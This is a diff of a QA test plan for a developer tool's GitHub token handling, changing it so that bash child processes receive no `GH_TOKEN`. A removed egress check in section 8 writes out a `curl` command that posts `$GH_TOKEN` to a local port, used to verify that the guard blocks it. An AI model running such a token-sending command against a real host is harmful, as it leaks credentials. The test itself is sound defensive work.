@@ -5,7 +5,7 @@ sources (`PlanRuns`, `LocalChanges`, `PullRequests`, `Checkouts`), `Review::Queu
 socket or a file), `Delivery`, `Pending`, `Log` and `Poll`; lain-daemon's `offer.send` (it routes an offer to the newest
 attended chat in the row's checkout; `daemon.md` section 6 owns the routing), the chat's `QueueOffers` and
 `Frontend::Intake`'s offer; `Herdr::Workspaces`; `Forge::Gh::Account` and `Forge::Gh::Reads` (the configured GitHub account);
-the account's token lent to bash through `Exec::ChildEnv`; and the `reviews N+M` segment on the input pane header, the tmux status
+a bash child holding no `GH_TOKEN` (`gh` runs only through the forge flows); and the `reviews N+M` segment on the input pane header, the tmux status
 bar (`plugin/tmux/scripts/lain-status`, `Up::Hud`) and nvim's `require('lain').hud()`.
 
 **Status:** written 2026-11-17 from the code at main (`f6504763`) and `docs/commands.md`; revised 2026-11-18 for lain-daemon,
@@ -180,7 +180,7 @@ anything, so the point is made in §4: `lain queue open 'pr:qa-org/api#101'` run
 
 **`gh` asked as the configured account.** `grep 'api graphql' $QA/gh.log`: every call carries
 `GH_TOKEN=ghp_QAworkTOKEN...0001`, the `qa-work` token, and the log holds 1 `auth token --user qa-work` per process, not 1 per
-call. Wrong looks like: `GH_TOKEN=unset` (the account was not lent), or a token for another account.
+call. Wrong looks like: `GH_TOKEN=unset` on a forge call (the account was not applied), or a token for another account.
 
 ## 3: Real fzf, in a real pty
 
@@ -434,8 +434,8 @@ exit non-zero, no rows, no backtrace. A refusal is not memoised: add `nobody=ghp
 `gh.accounts` and run again in the same shell: it works.
 
 **Unhappy path 2, an unknown account does not stop a chat.** `LAIN_GH_ACCOUNT=nobody lain chat` starts. Nothing asks gh for a
-token until a command needs it (`grep -c 'auth token' $QA/gh.log` is 0 after launch). A bash call then runs with no `GH_TOKEN`
-and the account's refusal is shown once as a notice, not per command.
+token until a command needs it (`grep -c 'auth token' $QA/gh.log` is 0 after launch). A bash call runs with no `GH_TOKEN`, as it
+always does.
 
 **Unhappy path 3, an exported token wins, and says so.** `GH_TOKEN=ghp_QAexported000000000000000000000000004 lain queue prs`:
 expect the note `GH_TOKEN is exported, so gh runs as that token rather than the configured GitHub account qa-work` once, and the
@@ -445,7 +445,7 @@ stand-in's log to carry the exported token on every call.
 (`session-tree-and-export.md` §6) and `lain epic finish` use it too: drive 1 of them with the stand-in and confirm its log line
 carries the account's token.
 
-## 8: Bash's `gh`, under the account, with the token masked
+## 8: A bash child holds no GitHub token
 
 With a chat in `api`, `/mode ask`, `qa-work` configured and `$QA/shim` on the cockpit's `PATH`:
 
@@ -455,19 +455,19 @@ you> run `gh pr list` with bash, then run `env | grep GH_TOKEN`
 
 Approve each call. Expect:
 
-- `gh.log` records `argv: pr list | GH_TOKEN=ghp_QAworkTOKEN...0001`: the bash child was **lent** the account's token.
-- The tool result for `env | grep GH_TOKEN` shows `<redacted:N>` where the token is, with the usual trailer (`secret-boundary.md`
-  §4g), and the session file holds no byte of `ghp_QAworkTOKEN`: `grep -c ghp_QAwork "$LAIN_QA_JOURNAL"` is 0 for every
-  `tool_result` and `command_redacted` record. The `tool_use` record holds the command the model wrote, which has no token.
-- The model is told nothing of the token: the next request body, read from the journal, holds no `ghp_` string.
+- `gh.log` records `argv: pr list | GH_TOKEN=unset`: the bash child was handed no token; `gh` runs as the account only through the
+  forge flows (§2 to §7, `/share`, `lain epic finish`).
+- `env | grep GH_TOKEN` prints nothing, and `grep -c 'auth token' $QA/gh.log` does not grow for the bash calls.
+- The session file and the next request body hold no `ghp_` string.
 
-**Egress.** Ask the model to `curl -s -d "$GH_TOKEN" http://127.0.0.1:9`. Expect the call refused at egress before it runs (a
-lent value is learned by the egress guard, `Sensitivity::Secrets::Egress`), and nothing listening on port 9 sees a byte.
+**An exported token does not reach bash either.** Launch the chat with `GH_TOKEN=ghp_QAexported000000000000000000000000004` and
+`GITHUB_TOKEN` exported, and repeat: `env | grep -E 'GH_TOKEN|GITHUB_TOKEN'` prints nothing. The exported value is still masked and
+refused at egress if it appears in a result or a request (`secret-boundary.md` §4g).
 
-**The control.** With no account configured (`LAIN_GH_ACCOUNT` unset and the `github` line removed), `env | grep GH_TOKEN` prints
-nothing and `gh.log` shows `GH_TOKEN=unset`: lending is the account's doing, not a leak of the parent's environment.
+**The control.** With no account configured (`LAIN_GH_ACCOUNT` unset and the `github` line removed), the result is the same.
 
-**Unhappy path.** `LAIN_GH_ACCOUNT=nobody`: the first bash call still runs, with no `GH_TOKEN`, after 1 notice naming the account.
+**Unhappy path.** `LAIN_GH_ACCOUNT=nobody`: the first bash call runs exactly as above, and no notice about the account appears in
+the chat.
 
 ## 9: What another process writes must reach you as an offer, never as a run
 
